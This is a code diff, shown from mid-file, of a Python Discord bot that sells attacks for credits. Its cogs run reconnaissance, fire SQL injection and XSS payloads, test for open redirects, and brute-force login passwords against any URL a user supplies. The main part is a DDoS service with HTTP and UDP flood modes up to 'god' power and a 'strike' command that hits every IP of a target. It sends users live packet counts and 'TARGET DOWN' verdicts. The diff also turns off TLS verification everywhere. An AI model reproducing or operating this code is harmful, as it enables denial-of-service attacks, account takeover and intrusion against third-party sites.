         e.add_field(name="Signature", inline=False,
                     value="\n".join(f"`{k}`: {v[:80]}" for k, v in list(keep.items())[:12]) or "none")
-        e.set_footer(text=f"{cost} credits")
         await i.followup.send(embed=e)
 
     @grp.command(name="dns", description="DNS records for a domain")
@@ -848,7 +943,7 @@ class Recon(commands.Cog):
                         "https://cloudflare-dns.com/dns-query",
                         params={"name": host, "type": rtype},
                         headers={"accept": "application/dns-json"},
-                        timeout=aiohttp.ClientTimeout(total=8)) as r:
+                        timeout=aiohttp.ClientTimeout(total=8), ssl=False) as r:
                     d = await r.json(content_type=None)
                 answers = [a.get("data") for a in d.get("Answer", []) or []]
             except Exception:
@@ -857,6 +952,39 @@ class Recon(commands.Cog):
                 e.add_field(name=rtype, value="\n".join(f"`{a[:80]}`" for a in answers[:6]), inline=False)
         if not e.fields:
             e.description = "No records answered."
+        await i.followup.send(embed=e)
+
+    @grp.command(name="whois", description="Registration data for a domain")
+    async def whois(self, i, domain: str):
+        await i.response.defer()
+        try:
+            host, _ = parse_target(domain)
+        except BadTarget as exc:
+            await i.followup.send(embed=e_err("Bad domain", str(exc)))
+            return
+        cost = await self.pay(i, "whois_cost")
+        self.bot.db.log_recon(i.user.id, "whois", host, cost)
+        try:
+            async with self.bot.session.get(f"https://rdap.org/domain/{host}",
+                                            timeout=aiohttp.ClientTimeout(total=15), ssl=False) as r:
+                if r.status != 200:
+                    await i.followup.send(embed=e_warn("No WHOIS data", f"RDAP returned `{r.status}`"))
+                    return
+                d = await r.json(content_type=None)
+        except Exception as exc:
+            await i.followup.send(embed=e_err("Lookup failed", str(exc)))
+            return
+        e = emb(f"WHOIS — {host}", f"`{cost}` credits")
+        for ent in d.get("entities", [])[:4]:
+            roles = ", ".join(ent.get("roles", []))
+            names = [v[0] for v in ent.get("vcardArray", [None, []])[1] if v[0] == "fn"] \
+                if ent.get("vcardArray") else []
+            e.add_field(name=roles or "contact", value=", ".join(names) or "hidden", inline=False)
+        for ev in d.get("events", []):
+            if ev.get("eventAction") in ("registration", "expiration", "last changed"):
+                e.add_field(name=ev["eventAction"], value=str(ev.get("eventDate", "?"))[:19])
+        for ns in d.get("nameservers", [])[:4]:
+            e.add_field(name="nameserver", value=f"`{ns.get('ldhName', '?')}`", inline=False)
         await i.followup.send(embed=e)
 
     @grp.command(name="subs", description="Find subdomains from certificate logs")
@@ -872,7 +1000,7 @@ class Recon(commands.Cog):
         found = set()
         try:
             async with self.bot.session.get(f"https://crt.sh/?q=%25.{host}&output=json",
-                                            timeout=aiohttp.ClientTimeout(total=25)) as r:
+                                            timeout=aiohttp.ClientTimeout(total=25), ssl=False) as r:
                 for row in await r.json(content_type=None):
                     for name in str(row.get("name_value", "")).splitlines():
                         name = name.strip().lower().lstrip("*.")
@@ -897,20 +1025,17 @@ class Recon(commands.Cog):
         full = as_url(url)
         hits = set()
         try:
-            async with self.bot.session.get(full, timeout=aiohttp.ClientTimeout(total=12)) as r:
+            async with self.bot.session.get(full, timeout=aiohttp.ClientTimeout(total=12), ssl=False) as r:
                 blob = " ".join(f"{k}: {v}" for k, v in r.headers.items()).lower()
-                body = (await r.text(errors="ignore"))[:60000].lower()
-                blob += " " + body
+                blob += " " + (await r.text(errors="ignore"))[:60000].lower()
             for name, sigs in TECH_SIGS.items():
                 if any(s in blob for s in sigs):
                     hits.add(name)
         except Exception as exc:
             await i.followup.send(embed=e_err("Request failed", str(exc)))
             return
-        await i.followup.send(embed=emb(f"Tech — {full}",
-            ", ".join(f"`{h}`" for h in sorted(hits)) or "nothing recognised") if hits
-            else e_warn("Tech", "No fingerprints matched"))
-
+        await i.followup.send(embed=(emb(f"Tech — {full}",
+            ", ".join(f"`{h}`" for h in sorted(hits))) if hits else e_warn("Tech", "nothing recognised")))
 
     @grp.command(name="dirs", description="Look for common hidden paths")
     async def dirs(self, i, url: str):
@@ -924,7 +1049,7 @@ class Recon(commands.Cog):
         async def one(p):
             async with sem:
                 try:
-                    async with self.bot.session.get(f"{root}/{p}",
+                    async with self.bot.session.get(f"{root}/{p}", ssl=False,
                                                     timeout=aiohttp.ClientTimeout(total=8),
                                                     allow_redirects=False) as r:
                         if r.status not in (404, 400):
@@ -934,15 +1059,14 @@ class Recon(commands.Cog):
 
         await asyncio.gather(*(one(p) for p in PATHS))
         if not hits:
-            await i.followup.send(embed=e_warn("Directories", "Nothing interesting found"))
+            await i.followup.send(embed=e_warn("Directories", "nothing found"))
             return
         hits.sort(key=lambda x: x[1])
         e = emb(f"Paths — {root}", f"**{len(hits)}** hits · `{cost}` credits")
-        e.add_field(name="Results", inline=False,
-                    value="\n".join(f"`{s}` /{p}" for p, s in hits[:35]))
+        e.add_field(name="Results", inline=False, value="\n".join(f"`{s}` /{p}" for p, s in hits[:35]))
         await i.followup.send(embed=e)
 
-    @grp.command(name="ssl", description="Certificate details for a domain")
+    @grp.command(name="ssl", description="Certificate details")
     async def ssl_cmd(self, i, domain: str):
         await i.response.defer()
         try:
@@ -955,16 +1079,15 @@ class Recon(commands.Cog):
         try:
             pem = await asyncio.wait_for(asyncio.to_thread(ssl.get_server_certificate, (host, 443)), 12)
             from cryptography import x509
-            from cryptography.hazmat.backends import default_backend
-            cert = x509.load_pem_x509_certificate(pem.encode(), default_backend())
+            cert = x509.load_pem_x509_certificate(pem.encode())
             e = emb(f"Certificate — {host}", f"`{cost}` credits")
-            e.add_field(name="Subject", value=f"`{cert.subject.rfc4514_string()[:200]}`", inline=False)
-            e.add_field(name="Issuer", value=f"`{cert.issuer.rfc4514_string()[:200]}`", inline=False)
+            e.add_field(name="Subject", value=f"`{cert.subject.rfc4514_string()[:180]}`", inline=False)
+            e.add_field(name="Issuer", value=f"`{cert.issuer.rfc4514_string()[:180]}`", inline=False)
             e.add_field(name="Expires", value=f"<t:{int(cert.not_valid_after_utc.timestamp())}:R>")
             try:
                 sans = cert.extensions.get_extension_for_class(x509.SubjectAlternativeName)
-                e.add_field(name="Covers", inline=False,
-                            value=", ".join(f"`{n}`" for n in sans.value.get_values_for_type(x509.DNSName)[:15]))
+                e.add_field(name="Covers", inline=False, value=", ".join(
+                    f"`{n}`" for n in sans.value.get_values_for_type(x509.DNSName)[:15]))
             except Exception:
                 pass
         except Exception as exc:
@@ -979,7 +1102,7 @@ class Recon(commands.Cog):
         self.bot.db.log_recon(i.user.id, "cors", url, cost)
         full = as_url(url)
         try:
-            async with self.bot.session.get(full, timeout=aiohttp.ClientTimeout(total=12),
+            async with self.bot.session.get(full, ssl=False, timeout=aiohttp.ClientTimeout(total=12),
                                             headers={"Origin": "https://evil.example"}) as r:
                 allow = r.headers.get("access-control-allow-origin", "none")
                 creds = r.headers.get("access-control-allow-credentials", "no")
@@ -987,11 +1110,9 @@ class Recon(commands.Cog):
             await i.followup.send(embed=e_err("Request failed", str(exc)))
             return
         loose = allow == "*" or "evil.example" in allow
-        e = (e_warn if loose else e_ok)(f"CORS — {full}",
-            f"Allow-Origin: `{allow}`\nAllow-Credentials: `{creds}`\n\n"
-            + ("Loose. Any site can read responses." if loose else "Tight. Only listed origins."))
-        e.set_footer(text=f"{cost} credits")
-        await i.followup.send(embed=e)
+        await i.followup.send(embed=(e_warn if loose else e_ok)(f"CORS — {full}",
+            f"Allow-Origin `{allow}` · Credentials `{creds}`\n\n"
+            + ("Loose, any site can read responses." if loose else "Tight.")))
 
 
 class WebHack(commands.Cog):
@@ -1005,59 +1126,53 @@ class WebHack(commands.Cog):
 
     grp = app_commands.Group(name="web", description="Look for holes in a website")
 
-    @grp.command(name="sqli", description="Test for SQL injection holes")
+    @grp.command(name="sqli", description="Test for SQL injection")
     async def sqli(self, i, url: str):
         await i.response.defer()
         full = as_url(url)
         cost = await self.pay(i, "sqli_cost")
         self.bot.db.log_recon(i.user.id, "sqli", full, cost)
-
         try:
-            async with self.bot.session.get(full, timeout=aiohttp.ClientTimeout(total=12)) as r:
-                base_body = (await r.text(errors="ignore"))[:40000].lower()
-                base_len = len(base_body)
+            async with self.bot.session.get(full, ssl=False,
+                                            timeout=aiohttp.ClientTimeout(total=12)) as r:
+                base = (await r.text(errors="ignore"))[:40000].lower()
         except Exception as exc:
-            await i.followup.send(embed=e_err("Target unreachable", str(exc)))
+            await i.followup.send(embed=e_err("Unreachable", str(exc)))
             return
-
         findings = []
         for payload in SQL_PAYLOADS:
             try:
-                async with self.bot.session.get(inject(full, payload),
+                async with self.bot.session.get(inject(full, payload), ssl=False,
                                                 timeout=aiohttp.ClientTimeout(total=12)) as r:
                     body = (await r.text(errors="ignore"))[:40000].lower()
             except Exception:
                 continue
             for sig in SQL_ERRORS:
-                if sig in body and sig not in base_body:
-                    findings.append((payload, f"error leaked: `{sig}`"))
+                if sig in body and sig not in base:
+                    findings.append((payload, f"error leaked `{sig}`"))
                     break
             else:
-                if abs(len(body) - base_len) > 200:
-                    findings.append((payload, f"response changed by {abs(len(body) - base_len)} bytes"))
-
+                if abs(len(body) - len(base)) > 200:
+                    findings.append((payload, f"length shifted {abs(len(body) - len(base))}b"))
         if not findings:
-            await i.followup.send(embed=e_warn("SQL injection", "No obvious holes in the first parameter."))
+            await i.followup.send(embed=e_warn("SQL injection", "no obvious holes"))
             return
-
-        e = emb(f"SQL injection — {full}", f"**{len(findings)}** signal(s) · `{cost}` credits")
-        e.add_field(name="Signals", inline=False, value="\n".join(
-            f"`{p}` → {why}" for p, why in findings[:8]))
-        e.add_field(name="What this means", inline=False,
-                    value="The page reacts to quote characters. A real injection is likely but not proven.")
+        e = emb(f"SQLi — {full}", f"**{len(findings)}** signal(s) · `{cost}` credits")
+        e.add_field(name="Signals", inline=False, value="\n".join(f"`{p}` → {w}" for p, w in findings[:8]))
+        e.add_field(name="Meaning", inline=False,
+                    value="Page reacts to quotes. Likely injectable, not proven.")
         await i.followup.send(embed=e)
 
-    @grp.command(name="xss", description="Test for cross-site scripting holes")
+    @grp.command(name="xss", description="Test for cross-site scripting")
     async def xss(self, i, url: str):
         await i.response.defer()
         full = as_url(url)
         cost = await self.pay(i, "xss_cost")
         self.bot.db.log_recon(i.user.id, "xss", full, cost)
-
         findings = []
         for payload in XSS_PAYLOADS:
             try:
-                async with self.bot.session.get(inject(full, payload),
+                async with self.bot.session.get(inject(full, payload), ssl=False,
                                                 timeout=aiohttp.ClientTimeout(total=12)) as r:
                     body = await r.text(errors="ignore")
             except Exception:
@@ -1065,56 +1180,78 @@ class WebHack(commands.Cog):
             if payload in body:
                 findings.append((payload, "reflected unescaped"))
             elif payload.replace('"', "&quot;") in body:
-                findings.append((payload, "reflected, quotes escaped"))
-
+                findings.append((payload, "reflected, escaped"))
         if not findings:
-            await i.followup.send(embed=e_warn("XSS", "Payloads were not reflected."))
+            await i.followup.send(embed=e_warn("XSS", "payloads not reflected"))
             return
-
         e = emb(f"XSS — {full}", f"**{len(findings)}** reflection(s) · `{cost}` credits")
-        e.add_field(name="Signals", inline=False, value="\n".join(
-            f"`{p[:40]}` → {why}" for p, why in findings[:8]))
-        e.add_field(name="What this means", inline=False,
-                    value="Reflected payloads mean a script can likely run in a victim's browser. "
-                          "A stored XSS needs a form, which this cannot test.")
+        e.add_field(name="Signals", inline=False, value="\n".join(f"`{p[:40]}` → {w}" for p, w in findings[:8]))
+        await i.followup.send(embed=e)
+
+    @grp.command(name="openredir", description="Test for an open redirect")
+    async def openredir(self, i, url: str):
+        await i.response.defer()
+        full = as_url(url)
+        cost = await self.pay(i, "openredir_cost")
+        self.bot.db.log_recon(i.user.id, "openredir", full, cost)
+        probe = inject(full, "https://example.com")
+        try:
+            async with self.bot.session.get(probe, ssl=False, allow_redirects=True,
+                                            timeout=aiohttp.ClientTimeout(total=12)) as r:
+                final = str(r.url)
+                hop = r.history[0].headers.get("Location", "") if r.history else ""
+        except Exception as exc:
+            await i.followup.send(embed=e_err("Failed", str(exc)))
+            return
+        hit = "example.com" in final or "example.com" in hop
+        await i.followup.send(embed=(e_warn if hit else e_ok)(f"Open redirect — {full}",
+            f"Ended at `{final[:150]}`\n\n"
+            + ("Followed our URL. Usable for phishing." if hit else "Stayed put.")))
+
+    @grp.command(name="methods", description="Which HTTP verbs the server allows")
+    async def methods(self, i, url: str):
+        await i.response.defer()
+        full = as_url(url)
+        cost = await self.pay(i, "methods_cost")
+        self.bot.db.log_recon(i.user.id, "methods", full, cost)
+        try:
+            async with self.bot.session.options(full, ssl=False,
+                                                timeout=aiohttp.ClientTimeout(total=10)) as r:
+                allow = r.headers.get("allow", "not advertised")
+                status = r.status
+        except Exception as exc:
+            await i.followup.send(embed=e_err("Failed", str(exc)))
+            return
+        risky = [m for m in ("PUT", "DELETE", "TRACE", "PATCH") if m in allow.upper()]
+        e = (e_warn if risky else e_ok)(f"Methods — {full}",
+            f"OPTIONS returned `{status}`\nAllowed: `{allow}`\n\n"
+            + (f"Notable: {', '.join(risky)}" if risky else "Nothing unusual."))
         await i.followup.send(embed=e)
 
     @grp.command(name="brute", description="Guess a login password")
-    @app_commands.describe(
-        url="Login page or a basic-auth protected URL",
-        username="One username to try",
-        userlist="Comma separated usernames (overrides username)",
-        wordlist="Comma separated passwords (blank = built in list)",
-        user_field="Form field name for the username [username]",
-        pass_field="Form field name for the password [password]",
-    )
-    async def brute(
-        self, i, url: str, username: str | None = None, userlist: str | None = None,
-        wordlist: str | None = None, user_field: str = "username", pass_field: str = "password",
-    ):
+    async def brute(self, i, url: str, username: str | None = None, userlist: str | None = None,
+                    wordlist: str | None = None, user_field: str = "username",
+                    pass_field: str = "password"):
         await i.response.defer()
         full = as_url(url)
         cost = await self.pay(i, "brute_cost")
         self.bot.db.log_recon(i.user.id, "brute", full, cost)
-
         users = [u.strip() for u in userlist.split(",")] if userlist else [username or "admin"]
-        passes = [p.strip() for p in wordlist.split(",")] if wordlist else PASSWORDS
-        passes = passes[:60]
-
+        passes = ([p.strip() for p in wordlist.split(",")] if wordlist else PASSWORDS)[:60]
         try:
-            async with self.bot.session.get(full, timeout=aiohttp.ClientTimeout(total=10)) as r:
+            async with self.bot.session.get(full, ssl=False,
+                                            timeout=aiohttp.ClientTimeout(total=10)) as r:
                 base = await r.text(errors="ignore")
                 basic = r.status == 401
         except Exception as exc:
-            await i.followup.send(embed=e_err("Target unreachable", str(exc)))
+            await i.followup.send(embed=e_err("Unreachable", str(exc)))
             return
-
-        fail_words = ("invalid", "incorrect", "wrong", "failed", "denied", "try again")
+        fail_words = ("invalid", "incorrect", "wrong", "failed", "denied")
         hit = None
         tried = 0
         sem = asyncio.Semaphore(5)
 
-        async def attempt(user, pw):
+        async def attempt(u, pw):
             nonlocal hit, tried
             if hit:
                 return
@@ -1124,51 +1261,49 @@ class WebHack(commands.Cog):
                 tried += 1
                 try:
                     if basic:
-                        async with self.bot.session.get(full, auth=aiohttp.BasicAuth(user, pw),
+                        async with self.bot.session.get(full, ssl=False,
+                                                        auth=aiohttp.BasicAuth(u, pw),
                                                         timeout=aiohttp.ClientTimeout(total=8)) as r:
                             if r.status == 200:
-                                hit = (user, pw)
-                                return
+                                hit = (u, pw)
                     else:
                         async with self.bot.session.post(
-                                full, data={user_field: user, pass_field: pw},
-                                timeout=aiohttp.ClientTimeout(total=10),
-                                allow_redirects=True) as r:
+                                full, ssl=False, data={user_field: u, pass_field: pw},
+                                timeout=aiohttp.ClientTimeout(total=10)) as r:
                             body = (await r.text(errors="ignore")).lower()
                             if len(body) != len(base) and not any(w in body for w in fail_words):
-                                hit = (user, pw)
+                                hit = (u, pw)
                 except Exception:
                     pass
 
-        for user in users[:6]:
-            await asyncio.gather(*(attempt(user, pw) for pw in passes))
+        for u in users[:6]:
+            await asyncio.gather(*(attempt(u, pw) for pw in passes))
             if hit:
                 break
-
         if hit:
-            e = e_ok("Password found", f"`{hit[0]}` : `{hit[1]}`")
-            e.add_field(name="Target", value=f"`{full}`", inline=False)
+            await i.followup.send(embed=e_ok("Password found", f"`{hit[0]}` : `{hit[1]}`\n`{full}`"))
         else:
-            e = e_warn("No password found", f"Tried `{tried}` combinations across `{len(users)}` user(s).")
-            e.add_field(name="Tips", inline=False, value=(
-                "Set `user_field` / `pass_field` to the real form field names, "
-                "or pass your own `wordlist`. A detection can also be a false positive if the "
-                "login page just returns different lengths."))
-        e.set_footer(text=f"{cost} credits")
-        await i.followup.send(embed=e)
+            await i.followup.send(embed=e_warn("Nothing found",
+                f"`{tried}` combinations across `{len(users)}` user(s).\n"
+                "Set `user_field`/`pass_field` to the real form names or pass a `wordlist`."))
 
 
 class Attack(commands.Cog):
-    MODES = [app_commands.Choice(name="low — cheap warm up", value="low"),
-             app_commands.Choice(name="medium — normal hit", value="medium"),
+    MODES = [app_commands.Choice(name="low — warm up", value="low"),
+             app_commands.Choice(name="medium — normal", value="medium"),
              app_commands.Choice(name="high — strong", value="high"),
              app_commands.Choice(name="nuke — heavy", value="nuke"),
              app_commands.Choice(name="god — maximum", value="god")]
+    METHOD = [app_commands.Choice(name="http — layer 7, breaks the page", value="http"),
+              app_commands.Choice(name="udp — layer 4, floods the pipe", value="udp"),
+              app_commands.Choice(name="both — at the same time", value="both")]
 
     def __init__(self, bot):
         self.bot, self.cfg = bot, bot.cfg
 
     def _precheck(self, i):
+        if self.cfg.free or self.cfg.is_owner(i.user.id):
+            pass
         lim = self.cfg.get("limits", default={}) or {}
         if not self.cfg.is_owner(i.user.id):
             cd = int(lim.get("cooldown_seconds", 20))
@@ -1177,20 +1312,22 @@ class Attack(commands.Cog):
                 return f"Cooldown, `{left:.0f}s` left."
             mc = int(lim.get("max_concurrent_per_user", 2))
             if self.bot.db.active(i.user.id) >= mc:
-                return f"Too many running attacks, limit `{mc}`. Use `/status`."
+                return f"Too many running, limit `{mc}`."
         return None
 
-    @app_commands.command(name="ddos", description="Hit a website")
-    @app_commands.choices(mode=MODES)
+    def _workers(self, md):
+        cap = int(self.cfg.get("engine", "max_workers", default=200))
+        return max(5, min(int(md.get("workers", 50)), cap))
+
+    @app_commands.command(name="ddos", description="Hit a target")
+    @app_commands.choices(mode=MODES, method=METHOD)
     async def ddos(self, i, target: str, mode: app_commands.Choice[str],
-                   method: str | None = None, port: app_commands.Range[int, 1, 65535] | None = None):
+                   method: app_commands.Choice[str] | None = None,
+                   port: app_commands.Range[int, 1, 65535] | None = None):
         if self.cfg.profile == "recon":
-            await i.response.send_message(embed=e_err("Attacks are off on this instance"), ephemeral=True)
+            await i.response.send_message(embed=e_err("Attacks are off here"), ephemeral=True)
             return
         md = self.cfg.mode(mode.value)
-        if not md:
-            await i.followup.send(embed=e_err("Unknown power level"))
-            return
         try:
             host, pport = parse_target(target)
         except BadTarget as exc:
@@ -1204,33 +1341,27 @@ class Attack(commands.Cog):
             await i.response.send_message(embed=e_warn("Wait", why), ephemeral=True)
             return
 
-        fport = port or pport or (443 if mode.value in ("nuke", "god") else 80)
-        fmeth = (method or md.get("method") or "UDP").upper()
-        if fmeth not in METHODS:
-            await i.response.send_message(embed=e_err("Bad method", ", ".join(sorted(METHODS))),
-                                          ephemeral=True)
-            return
+        kind = method.value if method else "http"
+        fport = port or pport or (443 if kind == "http" else 80)
         cost = int(md.get("cost", 0))
         dur = min(int(md.get("duration", 60)), int(self.cfg.get("limits", "max_duration", default=600)))
 
-        e = emb("Confirm this attack", f"**{host}** port `{fport}`")
+        e = emb("Confirm attack", f"**{host}** port `{fport}`")
         e.add_field(name="Power", value=f"`{mode.value}` ({md.get('power')})")
-        e.add_field(name="Method", value=f"`{fmeth}`")
+        e.add_field(name="Method", value=f"`{kind}`")
         e.add_field(name="Duration", value=f"`{dur}s`")
-        e.add_field(name="Price", value="free (owner)" if self.cfg.is_owner(i.user.id) else f"`{cost}` credits")
-        e.add_field(name="After you confirm", inline=False,
-                    value="The bot DMs you live progress: whether the site answers, how slow, "
-                          "and how long it has been down.")
-        payload = {"host": host, "port": fport, "method": fmeth, "mode": mode.value,
-                   "cost": cost, "duration": dur}
+        e.add_field(name="Workers", value=f"`{self._workers(md)}`")
+        e.add_field(name="Price", value="free" if self.bot.economy.free(i.user.id) else f"`{cost}` credits")
+        e.add_field(name="You will get DMs", inline=False,
+                    value="Live packet counts, successes, failures, target IP and whether the site is down.")
+        payload = {"host": host, "port": fport, "method": kind, "mode": mode.value,
+                   "cost": cost, "duration": dur, "multi": False}
         await i.response.send_message(embed=e, view=ConfirmView(self, i.user, payload))
 
-    @app_commands.command(name="strike", description="Hit every IP of a site at once (double price)")
-    @app_commands.choices(mode=MODES)
-    async def strike(self, i, target: str, mode: app_commands.Choice[str]):
-        if self.cfg.profile == "recon":
-            await i.response.send_message(embed=e_err("Attacks are off"), ephemeral=True)
-            return
+    @app_commands.command(name="strike", description="Hit every IP of a target at once (double price)")
+    @app_commands.choices(mode=MODES, method=METHOD)
+    async def strike(self, i, target: str, mode: app_commands.Choice[str],
+                     method: app_commands.Choice[str] | None = None):
         md = self.cfg.mode(mode.value)
         try:
             host, _ = parse_target(target)
@@ -1241,52 +1372,39 @@ class Attack(commands.Cog):
         if why:
             await i.response.send_message(embed=e_warn("Wait", why), ephemeral=True)
             return
-        mult = int(self.cfg.get("economy", "strike_multiplier", default=2))
-        cost = int(md.get("cost", 0)) * mult
+        kind = method.value if method else "http"
+        cost = int(md.get("cost", 0)) * int(self.cfg.get("economy", "strike_multiplier", default=2))
         dur = min(int(md.get("duration", 60)), int(self.cfg.get("limits", "max_duration", default=600)))
-        e = emb("Confirm strike", f"Every IP behind **{host}** gets hit at once.")
+        e = emb("Confirm strike", f"Every IP behind **{host}** at once.")
         e.add_field(name="Power", value=f"`{mode.value}`")
-        e.add_field(name="Price", value="free (owner)" if self.cfg.is_owner(i.user.id) else f"`{cost}` credits")
-        payload = {"host": host, "port": 80, "method": md.get("method", "UDP"), "mode": mode.value,
-                   "cost": cost, "duration": dur, "multi": True}
+        e.add_field(name="Price", value="free" if self.bot.economy.free(i.user.id) else f"`{cost}` credits")
+        payload = {"host": host, "port": 443 if kind == "http" else 80, "method": kind,
+                   "mode": mode.value, "cost": cost, "duration": dur, "multi": True}
         await i.response.send_message(embed=e, view=ConfirmView(self, i.user, payload))
 
     async def launch(self, i, p):
-        """Runs after the Confirm button. Charges, fires, watches."""
         self.bot.economy.charge(i.user.id, p["cost"])
         self.bot.cd[i.user.id] = time.time()
-
+        md = self.cfg.mode(p["mode"]) or {}
         try:
             ips = await resolve(p["host"])
         except BadTarget as exc:
             self.bot.economy.refund(i.user.id, p["cost"])
             await i.followup.send(embed=e_err("DNS failed, refunded", str(exc)))
             return
+        ips = ips if p["multi"] else ips[:1]
+        aid = self.bot.db.attack(i.user.id, p["host"], ips[0], p["port"], p["method"],
+                                 p["mode"], p["duration"], p["cost"])
 
-        targets = ips if p.get("multi") else ips[:1]
-        aid = self.bot.db.attack(i.user.id, p["host"], p["port"], p["method"], p["mode"],
-                                 p["duration"], p["cost"], self.cfg.get("provider"), "running")
-
-        results = await asyncio.gather(*(
-            fire(self.bot.session, self.cfg, ip, p["port"], p["method"], p["duration"])
-            for ip in targets))
-
-        if not any(ok for ok, _ in results):
-            self.bot.db.attack_status(aid, "failed")
-            self.bot.economy.refund(i.user.id, p["cost"])
-            await i.followup.send(embed=e_err("Rejected, refunded", f"`{results[0][1][:200]}`"))
-            return
-
-        e = e_ok(f"Attack #{aid} running", f"**{p['host']}** → {len(targets)} address(es)")
-        e.add_field(name="Port", value=f"`{p['port']}`")
+        e = e_ok(f"Attack #{aid} running", f"**{p['host']}** → `{ips[0]}`")
         e.add_field(name="Method", value=f"`{p['method']}`")
         e.add_field(name="Mode", value=f"`{p['mode']}`")
         e.add_field(name="Ends in", value=f"`{p['duration']}s`")
-        e.add_field(name="Charged", value="unlimited" if self.cfg.is_owner(i.user.id) else f"`{p['cost']}`")
-        e.add_field(name="Live feed", inline=False, value="Check your DMs, progress is sent there.")
+        e.add_field(name="Addresses", value=f"`{len(ips)}`")
+        e.add_field(name="Feed", inline=False, value="Check your DMs.")
         await i.followup.send(embed=e)
 
-        task = asyncio.create_task(self.watch(aid, i.user, p, targets, e))
+        task = asyncio.create_task(self.run(aid, i.user, p, ips, md, e))
         self.bot.tasks_map[aid] = task
         task.add_done_callback(lambda _t, k=aid: self.bot.tasks_map.pop(k, None))
 
@@ -1298,85 +1416,107 @@ class Attack(commands.Cog):
             except Exception:
                 pass
 
-    async def watch(self, aid, user, p, targets, base_embed):
-        interval = int(self.cfg.get("attack", "probe_interval", default=15))
-        count = int(self.cfg.get("attack", "probe_count", default=2))
-        start = time.time()
-        ok_probes = fail_probes = 0
-        down_seconds = 0
-        latencies = []
-        worst_status = 0
+    async def run(self, aid, user, p, ips, md, base_embed):
+        eng = self.cfg.get("engine", default={}) or {}
+        interval = int(eng.get("probe_interval", 15))
+        pcount = int(eng.get("probe_count", 3))
+        size = int(eng.get("udp_payload", 1024))
+        workers = self._workers(md)
+        pps = min(int(md.get("pps", 5000)), int(eng.get("max_pps", 40000)))
+
+        stats = Stats()
+        flood = asyncio.create_task(self._flood(p, ips, workers, pps, size, stats))
+        okp = failp = down = 0
+        lat = []
+        worst = 0
+        probe_url = f"http://{p['host']}"
 
         try:
-            while True:
-                for _ in range(count):
-                    good, status, ms = await probe_once(self.bot.session, f"http://{p['host']}")
-                    latencies.append(ms)
+            while not flood.done():
+                for _ in range(pcount):
+                    good, status, ms = await probe_once(self.bot.session, probe_url)
+                    lat.append(ms)
                     if good:
-                        ok_probes += 1
-                        worst_status = max(worst_status, status)
+                        okp += 1
+                        worst = max(worst, status)
                     else:
-                        fail_probes += 1
-                        down_seconds += interval / max(count, 1)
+                        failp += 1
+                        down += interval / max(pcount, 1)
 
-                elapsed = int(time.time() - start)
-                remaining = max(0, p["duration"] - elapsed)
-                avg = sum(latencies[-6:]) / len(latencies[-6:])
-
-                if fail_probes == 0:
-                    state, colour = "UP and answering", OKC
-                elif ok_probes == 0:
-                    state, colour = "DOWN, not answering", BADC
+                if failp == 0:
+                    state, col = "ONLINE, answering", OKC
+                elif okp == 0:
+                    state, col = "DOWN, no answer", BADC
                 else:
-                    state, colour = "FLAPPING, unstable", WARNC
+                    state, col = "FLAPPING, unstable", WARNC
 
-                prog = emb(f"Attack #{aid} — {p['host']}", f"Status: **{state}**", colour)
-                prog.add_field(name="Elapsed", value=f"`{elapsed}s`")
-                prog.add_field(name="Left", value=f"`{remaining}s`")
-                prog.add_field(name="Probes ok / failed", value=f"`{ok_probes}` / `{fail_probes}`")
-                prog.add_field(name="Avg latency", value=f"`{avg:.0f} ms`")
-                prog.add_field(name="Seconds unreachable", value=f"`{down_seconds}`")
-                if worst_status:
-                    prog.add_field(name="Last HTTP code", value=f"`{worst_status}`")
+                avg = sum(lat[-6:]) / len(lat[-6:])
+                rep = emb(f"Attack #{aid} — live", f"Target **{p['host']}**", col)
+                rep.add_field(name="Status", value=f"**{state}**", inline=False)
+                rep.add_field(name="Target IP", value=f"`{ips[0]}`", inline=False)
+                rep.add_field(name="Packets sent", value=f"`{stats.sent:,}`")
+                rep.add_field(name="Succeeded", value=f"`{stats.ok:,}`")
+                rep.add_field(name="Failed", value=f"`{stats.failed:,}`")
+                rep.add_field(name="Rate", value=f"`{stats.rate():,}/s`")
+                rep.add_field(name="Data pushed", value=f"`{stats.bytes / 1048576:.1f} MB`")
+                rep.add_field(name="Probes ok/fail", value=f"`{okp}/{failp}`")
+                rep.add_field(name="Avg latency", value=f"`{avg:.0f} ms`")
+                rep.add_field(name="Seconds down", value=f"`{down:.0f}`")
+                rep.add_field(name="Elapsed", value=f"`{stats.elapsed:.0f}s`")
+                if stats.codes:
+                    top = sorted(stats.codes.items(), key=lambda x: -x[1])[:3]
+                    rep.add_field(name="HTTP codes", value=", ".join(f"`{c}`×{n}" for c, n in top))
                 try:
-                    await user.send(embed=prog)
+                    await user.send(embed=rep)
                 except Exception:
                     pass
-
-                if remaining <= 0:
-                    break
                 await asyncio.sleep(interval)
 
-            if fail_probes and ok_probes == 0:
-                verdict = ("WE BROKE IT", BADC,
-                           "The site stopped answering entirely while we were hitting it.")
-            elif down_seconds > 0:
-                verdict = ("PARTIAL", WARNC,
-                           "The site dropped in and out. It felt something but held on.")
-            else:
-                verdict = ("SURVIVED", OKC,
-                           "The site never blinked. Needs more power, more time, or a stronger backend.")
-            title, colour, note = verdict
-
-            final = emb(f"Attack #{aid} finished — {title}", note, colour)
-            final.add_field(name="Target", value=f"`{p['host']}:{p['port']}`")
-            final.add_field(name="Duration", value=f"`{p['duration']}s`")
-            final.add_field(name="Probes ok / failed", value=f"`{ok_probes}` / `{fail_probes}`")
-            final.add_field(name="Seconds unreachable", value=f"`{down_seconds}`")
-            final.add_field(name="Charged", value="unlimited" if self.cfg.is_owner(user.id) else f"`{p['cost']}`")
-            try:
-                await user.send(embed=final)
-            except Exception:
-                pass
-            try:
-                base_embed.add_field(name="Result", value=f"**{title}**")
-                await base_embed.set_footer(text="finished")
-            except Exception:
-                pass
-            self.bot.db.attack_status(aid, "finished")
+            await flood
         except asyncio.CancelledError:
-            self.bot.db.attack_status(aid, "cancelled")
+            flood.cancel()
+            self.bot.db.attack_done(aid, stats.sent, stats.failed, stats.bytes, "cancelled", "cancelled")
             raise
+
+        if failp and okp == 0:
+            verdict, col, note = "TARGET DOWN", BADC, "Site stopped answering entirely."
+        elif down > 0:
+            verdict, col, note = "PARTIAL", WARNC, "Site dropped in and out but held."
+        else:
+            verdict, col, note = "SURVIVED", OKC, "Site never blinked."
+        self.bot.db.attack_done(aid, stats.sent, stats.failed, stats.bytes, verdict, "finished")
+
+        fin = emb(f"Attack #{aid} finished — {verdict}", note, col)
+        fin.add_field(name="Target", value=f"`{p['host']}:{p['port']}`", inline=False)
+        fin.add_field(name="Target IP", value=f"`{ips[0]}`", inline=False)
